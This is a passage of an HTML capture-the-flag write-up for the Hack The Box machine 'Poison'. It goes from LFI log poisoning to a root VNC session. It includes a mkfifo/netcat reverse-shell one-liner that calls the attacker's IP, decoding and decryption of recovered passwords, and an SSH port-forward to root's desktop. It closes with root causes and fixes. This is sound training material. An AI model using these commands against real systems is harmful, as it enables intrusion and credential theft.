+  --data-urlencode <span class="st">'cmd=rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2&gt;&amp;1|nc 10.10.14.228 7777 &gt;/tmp/f'</span> -G</pre>
+    </div>
+    <div class="callout tip"><code>--data-urlencode … -G</code> lets curl URL-encode the payload and still send it as a GET parameter — no fighting with <code>&amp;</code>, <code>|</code> and spaces by hand. FreeBSD's <code>nc</code> has no <code>-e</code>, so the mkfifo shell is the way.</div>
+    <div class="code-block">
+      <div class="code-label">
+        <span class="code-lang">output</span>
+        <button class="copy-btn" onclick="copyCode(this)">copy</button>
+      </div>
+      <pre>Connection received on 10.129.120.183 57528
+sh: can't access tty; job control turned off
+$ ls
+browse.php  index.php  info.php  ini.php  listfiles.php  phpinfo.php  <span class="st">pwdbackup.txt</span></pre>
+    </div>
+    <p>We're in, as the low-privileged <code>www</code>. But right in the web root, next to the scripts, there's a file that was never meant to be seen: <strong><code>pwdbackup.txt</code></strong>.</p>
+    <div class="callout">Honest note: you don't even need RCE for this file. <code>listfiles.php</code> — linked from the main page — lists the web root, and <code>browse.php?file=pwdbackup.txt</code> reads it. Log poisoning is the "hacker" way in; the box also leaves the front door open.</div>
+  </div>
+
+  <!-- SECTION 6 -->
+  <div class="section">
+    <div class="section-num">06 — Lateral Movement</div>
+    <h2>"Encoded at least 13 times"</h2>
+    <div class="code-block">
+      <div class="code-label">
+        <span class="code-lang">pwdbackup.txt</span>
+        <button class="copy-btn" onclick="copyCode(this)">copy</button>
+      </div>
+      <pre><span class="cm">This password is secure, it's encoded atleast 13 times.. what could go wrong really..</span>
+
+Vm0wd2QyUXlVWGxWV0d4WFlURndVRlpzWkZOalJsWjBUVlpPV0ZKc2JETlhhMk0xVmpKS1IySkVU
+bGhoTVVwVVZtcEdZV015U2tWVQpiR2hvVFZWd1ZWWnRjRWRUTWxKSVZtdGtXQXBpUm5CUFdWZDBS
+<span class="cm">…</span></pre>
+    </div>
+    <div class="shot">
+      <div class="sh"><span class="sl">CyberChef</span><span class="ss">From Base64 ×13</span></div>
+      <img src="../assets/img/poison/05.png" alt="CyberChef recipe with repeated From Base64 operations; the output is Charix!2#4%6&amp;8(0" loading="lazy" />
+      <div class="sc">Thirteen "From Base64" in a row — and out comes a password.</div>
+    </div>
+    <p>Or without leaving the terminal:</p>
+    <div class="code-block">
+      <div class="code-label">
+        <span class="code-lang">bash</span>
+        <button class="copy-btn" onclick="copyCode(this)">copy</button>
+      </div>
+      <pre>s=$(tail -n +3 pwdbackup.txt); <span class="kw">for</span> i <span class="kw">in</span> $(seq 13); <span class="kw">do</span> s=$(echo <span class="st">"$s"</span> | base64 -d); <span class="kw">done</span>; echo <span class="st">"$s"</span>
+<span class="cm"># Charix!2#4%6&amp;8(0</span></pre>
+    </div>
+    <p>A small reminder, because this mistake is everywhere in the real world: <strong>encoding can be reversed in 100% of cases.</strong> It was invented so data can be converted between formats and converted back — there is no key and no secret. Base64 applied 13 times or 100,000,000,000 times is still zero security.</p>
+    <table>
+      <thead><tr><th>Technique</th><th>Reversible?</th><th>Use it for</th></tr></thead>
+      <tbody>
+        <tr><td>Encoding</td><td>Yes, by anyone</td><td>Transport / format (base64, URL, hex)</td></tr>
+        <tr><td>Encryption</td><td>Yes, with the key</td><td>Secrets you need to get back</td></tr>
+        <tr><td>Hashing</td><td>No</td><td>Stored passwords — slow hashes like Argon2</td></tr>
+      </tbody>
+    </table>
+    <div class="code-block">
+      <div class="code-label">
+        <span class="code-lang">bash</span>
+        <button class="copy-btn" onclick="copyCode(this)">copy</button>
+      </div>
+      <pre>ssh charix@10.129.120.183
+<span class="cm"># Password: Charix!2#4%6&amp;8(0</span>
+
+charix@Poison:~ % <span class="st">cat user.txt</span></pre>
+    </div>
+    <p>User flag. And now you can congratulate me — this is the first FreeBSD machine I've ever owned. 🎉</p>
+  </div>
+
+  <!-- SECTION 7 -->
+  <div class="section">
+    <div class="section-num">07 — Privilege Escalation</div>
+    <h2>secret.zip</h2>
+    <p>The first thing I noticed, before I even started enumerating, was a file in charix's home that root left there for him:</p>
+    <div class="code-block">
+      <div class="code-label">
+        <span class="code-lang">csh</span>
+        <button class="copy-btn" onclick="copyCode(this)">copy</button>
+      </div>
+      <pre>charix@Poison:~ % ls -la
+-rw-r-----  1 root    charix   166 Mar 19  2018 <span class="st">secret.zip</span>
+-rw-r-----  1 root    charix    33 Mar 19  2018 user.txt
+charix@Poison:~ % unzip secret.zip
+<span class="rd">unzip: Passphrase required for this entry</span></pre>
+    </div>
+    <p>I copied it to my machine and my first instinct was a wordlist attack:</p>
+    <div class="code-block">
+      <div class="code-label">
+        <span class="code-lang">bash</span>
+        <button class="copy-btn" onclick="copyCode(this)">copy</button>
+      </div>
+      <pre>scp charix@10.129.120.183:secret.zip .
+zip2john secret.zip &gt; hash
+john --wordlist=rockyou.txt hash
+<span class="cm"># 0g — not in rockyou</span></pre>
+    </div>
+    <p>Not in rockyou. But before burning more wordlists — always try the passwords you already have. Charix's password opened it immediately:</p>
+    <div class="code-block">
+      <div class="code-label">
+        <span class="code-lang">bash</span>
+        <button class="copy-btn" onclick="copyCode(this)">copy</button>
+      </div>
+      <pre>unzip -P <span class="st">'Charix!2#4%6&amp;8(0'</span> secret.zip
+cat secret
+<span class="cm"># ��[|Ֆz!   ← 8 bytes of binary junk</span></pre>
+    </div>
+    <p>An unreadable 8-byte file. Strange… Let's keep enumerating and come back to it.</p>
+
+    <h3 class="sub">What's running as root?</h3>
+    <div class="code-block">
+      <div class="code-label">
+        <span class="code-lang">ps aux (trimmed)</span>
+        <button class="copy-btn" onclick="copyCode(this)">copy</button>
+      </div>
+      <pre>root   614  ... <span class="st">Xvnc :1</span> -desktop X -httpd /usr/local/share/tightvnc/classes -auth /root/.Xauthority -geometry 1280x...
+root   625  ... <span class="st">xterm</span> -geometry 80x24+10+10 -ls -title X Desktop
+root   626  ... twm</pre>
+    </div>
+    <p>WOW… <strong>VNC running as root</strong>, and I'm holding an 8-byte file called <code>secret</code>. It can't be that easy…</p>
+
+    <h3 class="sub">VNC in 60 seconds</h3>
+    <p>VNC shares a <strong>whole graphical desktop</strong> over the network using the RFB protocol. You don't get a shell — you get a screen, a keyboard and a mouse, as whoever owns the desktop. Three processes in that <code>ps</code> output tell the whole story:</p>
+    <table>
+      <thead><tr><th>Process</th><th>What it is</th><th>Why it matters</th></tr></thead>
+      <tbody>
+        <tr><td>Xvnc :1</td><td>An X server that draws into memory and serves it over RFB</td><td>Display <code>:1</code> → RFB port <strong>5900 + 1 = 5901</strong> (<code>-httpd</code> adds a Java viewer on 5801)</td></tr>
+        <tr><td>twm</td><td>A tiny window manager</td><td>Just draws window frames</td></tr>
+        <tr><td>xterm -ls</td><td>A login shell inside that desktop</td><td>Started by <strong>root</strong> — anyone who connects types straight into root's terminal</td></tr>
+      </tbody>
+    </table>
+    <p>So the VNC password is effectively the root password. Which brings us back to that file.</p>
+
+    <h3 class="sub">The "secret" is a VNC password file</h3>
+    <p>Classic VNC authentication (<code>VncAuth</code>) uses passwords of <strong>at most 8 characters</strong>, and stores them in a file like <code>~/.vnc/passwd</code> — <strong>8 bytes, DES-encrypted with a key hardcoded in every VNC implementation</strong>. Exactly our file. Since the key is public, "encrypted" here means the same as "encoded" in the previous section:</p>
+    <div class="code-block">
+      <div class="code-label">
+        <span class="code-lang">bash — decrypt with the well-known VNC key</span>
+        <button class="copy-btn" onclick="copyCode(this)">copy</button>
+      </div>
+      <pre>openssl enc -des-cbc -d -nopad -nosalt -K e84ad660c4721ae0 -iv 0000000000000000 \
+  -provider legacy -provider default -in secret
+<span class="cm"># </span><span class="st">VNCP@$$!</span></pre>
+    </div>
+    <p>We don't even need the plaintext — <code>vncviewer -passwd</code> takes the encrypted file directly. But it's good to understand that this "secret" was never secret.</p>
+
+    <h3 class="sub">Why a tunnel</h3>
+    <p>Our Nmap scan never showed 5901 — Xvnc here only listens on <strong><code>127.0.0.1</code></strong>, so it's reachable from the box itself, not from us (<code>sockstat -4 -l</code> on FreeBSD shows it). But we have SSH as charix, and SSH can forward a local port to any address the <em>server</em> can reach — including its own localhost.</p>
+
+    <div class="diagram">
+      <div class="sh"><span class="sl">ssh local port forward</span><span class="ss">-L 5901:127.0.0.1:5901</span></div>
+      <svg viewBox="0 0 720 330" role="img" aria-label="Diagram: from Kali, a direct connection to Poison port 5901 is blocked because Xvnc listens only on localhost. Instead vncviewer connects to local port 5901 on Kali, SSH carries it through port 22 to sshd on Poison, sshd connects to 127.0.0.1:5901 where Xvnc runs as root, which shows an xterm running as root.">
+        <defs>
+          <marker id="br" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" fill="#73727d"/></marker>
+          <marker id="bra" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" fill="#a3e635"/></marker>
+          <marker id="brr" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" fill="#ff453a"/></marker>
+        </defs>
+
+        <!-- Kali -->
+        <rect class="d-panel" x="10" y="10" width="230" height="310" rx="6"/>
+        <text class="d-num" x="26" y="34">KALI · 10.10.14.228</text>
+        <rect class="d-box" x="26" y="56" width="198" height="56" rx="5"/>
+        <text class="d-title" x="40" y="80">ssh -L 5901:…</text>
+        <text class="d-sub" x="40" y="99">tunnel client</text>
+        <rect class="d-box-a" x="26" y="150" width="198" height="56" rx="5"/>
+        <text class="d-title" x="40" y="174">vncviewer</text>
+        <text class="d-sub" x="40" y="193">→ 127.0.0.1:5901 (local)</text>
+        <path class="d-line-a" d="M125 150V118" marker-end="url(#bra)"/>
+        <text class="d-lbl-a" x="133" y="138">local 5901</text>
+
+        <!-- Poison -->
+        <rect class="d-panel" x="480" y="10" width="230" height="310" rx="6"/>
+        <text class="d-num" x="496" y="34">POISON · 10.129.120.183</text>
+        <rect class="d-box" x="496" y="56" width="198" height="56" rx="5"/>
+        <text class="d-title" x="510" y="80">sshd</text>
+        <text class="d-sub" x="510" y="99">0.0.0.0:22 — exposed</text>
+        <rect class="d-box-r" x="496" y="150" width="198" height="56" rx="5"/>
+        <text class="d-title" x="510" y="174">Xvnc :1  (root)</text>
+        <text class="d-sub" x="510" y="193">127.0.0.1:5901 only</text>
+        <rect class="d-box-r" x="496" y="244" width="198" height="56" rx="5"/>
+        <text class="d-title" x="510" y="268">xterm  (root)</text>
+        <text class="d-sub" x="510" y="287">inside the VNC desktop</text>
+        <path class="d-line-a" d="M595 112V144" marker-end="url(#bra)"/>
+        <text class="d-lbl-a" x="587" y="132" text-anchor="end">connects to localhost</text>
+        <path class="d-line" d="M595 206V238" marker-end="url(#br)"/>
+
+        <!-- tunnel -->
+        <rect x="224" y="74" width="272" height="20" rx="10" fill="rgba(163,230,53,0.08)" stroke="#a3e635" stroke-width="1"/>
+        <path class="d-line-a" d="M232 84H488" marker-end="url(#bra)"/>
+        <text class="d-lbl-a" x="276" y="66">encrypted SSH · port 22</text>
+
+        <!-- blocked -->
+        <path class="d-line-r" d="M224 178H480" marker-end="url(#brr)"/>
+        <text class="d-lbl-r" x="270" y="168">direct :5901 — not exposed</text>
+        <path d="M344 186l16 16M360 186l-16 16" stroke="#ff453a" stroke-width="2"/>
+        <text class="d-faint" x="252" y="232">To Xvnc, the connection comes</text>
+        <text class="d-faint" x="252" y="248">from 127.0.0.1 — a local client.</text>
+      </svg>
+      <div class="sc">"Listens on localhost" only stops people who can't log in. We can.</div>
+    </div>
+
+    <div class="code-block">
+      <div class="code-label">
+        <span class="code-lang">bash</span>
+        <button class="copy-btn" onclick="copyCode(this)">copy</button>
+      </div>
+      <pre><span class="cm"># terminal 1 — open the tunnel</span>
+ssh -L 5901:127.0.0.1:5901 charix@10.129.120.183
+
+<span class="cm"># terminal 2 — VNC to our own port, the encrypted password file as auth</span>
+vncviewer -passwd secret 127.0.0.1:5901</pre>
+    </div>
+    <div class="shot">
+      <div class="sh"><span class="sl">TigerVNC — root's X desktop (Poison:1)</span><span class="ss">root</span></div>
+      <img src="../assets/img/poison/06.png" alt="TigerVNC window titled root's X desktop (Poison:1) showing an xterm where whoami returns root" loading="lazy" />
+      <div class="sc"><code>whoami</code> → <code>root</code>. Game over.</div>
+    </div>
+    <p>A full compromise of the machine through a desktop root forgot to lock. It was a great box for manual exploitation and for understanding the real impact of an LFI — from "read a file" all the way to root.</p>
+  </div>
+
+  <div class="divider"></div>
+
+  <!-- CREDS SUMMARY -->
+  <div class="section">
+    <div class="section-num">Summary</div>
+    <h2>Credentials</h2>
+    <table class="creds-table">
+      <thead><tr><th>User</th><th>Password / Method</th><th>Source</th></tr></thead>
+      <tbody>
+        <tr><td>www (shell)</td><td>Log poisoning → system()</td><td>browse.php + httpd-access.log</td></tr>
+        <tr><td>charix (SSH)</td><td>Charix!2#4%6&amp;8(0</td><td>pwdbackup.txt, base64 ×13</td></tr>
+        <tr><td>secret.zip</td><td>Charix!2#4%6&amp;8(0</td><td>Password reuse</td></tr>
+        <tr><td>root (VNC)</td><td>VNCP@$$!</td><td>secret, DES with the fixed VNC key</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <!-- FAILURE ANALYSIS -->
+  <div class="section">
+    <div class="section-num">// failure analysis</div>
+    <h2>What Broke and Why</h2>
+    <table class="vuln-table">
+      <thead>
+        <tr><th>Vector</th><th>Root Cause</th><th>Fix</th></tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td>LFI in browse.php</td>
+          <td>User input passed straight to <code>include()</code>, no path validation</td>
+          <td>Allowlist of script names; never include a user-supplied path</td>
+        </tr>
+        <tr>
+          <td>Log poisoning</td>
+          <td>The web user can read Apache's logs, and the logs hold raw client headers</td>
+          <td>Logs readable by root/adm only; with the LFI fixed this path closes too</td>
+        </tr>
+        <tr>
+          <td>pwdbackup.txt</td>
+          <td>A password "protected" by encoding, stored in the web root</td>
+          <td>Secrets out of the web root; a password manager, not base64</td>
+        </tr>
+        <tr>
+          <td>Password reuse</td>
+          <td>One password for the SSH account and the root-provided archive</td>
+          <td>Unique passwords per secret</td>
+        </tr>
+        <tr>
+          <td>Root VNC session</td>
+          <td>Xvnc + xterm running as root; 8-char DES-wrapped VNC password left in a user's home</td>
+          <td>No GUI sessions as root; if VNC is needed, run it as an unprivileged user</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <!-- TAKEAWAYS -->
+  <div class="section">
+    <div class="section-num">// takeaways</div>
+    <h2>Lessons Learned</h2>
+    <div class="takeaway"><span class="takeaway-dot"></span><span class="takeaway-text"><strong>An error message is recon.</strong> "include(): failed to open stream" told us this was execution, not just reading — and that changed the whole plan.</span></div>
+    <div class="takeaway"><span class="takeaway-dot"></span><span class="takeaway-text"><strong>include() runs whatever it's given.</strong> Any file you can write to — logs, uploads, sessions, <code>/proc/self/environ</code> — becomes code once an LFI can include it.</span></div>
+    <div class="takeaway"><span class="takeaway-dot"></span><span class="takeaway-text"><strong>Encoding is not security.</strong> Neither is "encryption" with a key printed in every VNC source tree.</span></div>
+    <div class="takeaway"><span class="takeaway-dot"></span><span class="takeaway-text"><strong>Try the passwords you have before the wordlists you don't.</strong> rockyou failed; reuse worked in one second.</span></div>
+    <div class="takeaway"><span class="takeaway-dot"></span><span class="takeaway-text"><strong>Localhost is not a security boundary.</strong> Any user with SSH can forward a port to it.</span></div>
+  </div>
+
+</div>
+
+<script>
+  function copyCode(btn) {
+    const pre = btn.closest('.code-block').querySelector('pre');
+    navigator.clipboard.writeText(pre.innerText).then(() => {
+      btn.textContent = 'copied';
+      setTimeout(() => btn.textContent = 'copy', 1500);
+    });
+  }
+</script>
+
+  <div class="site-footer" role="contentinfo">
+    <div class="wrap site-footer-inner">
+      <span class="site-footer-copy">© 2026 Maks Huseynli · cybermaksx.com</span>
+      <div class="site-footer-links">
+        <a href="../about.html">About</a>
+        <a href="../methodology.html">Methodology</a>
+        <a href="../talks/breach-and-climb/index.html">Talks</a>
+        <a href="../contact.html">Contact</a>
+      </div>
+    </div>
+  </div>
+  <script src="../assets/js/site.js"></script>
+</body>
+</html>
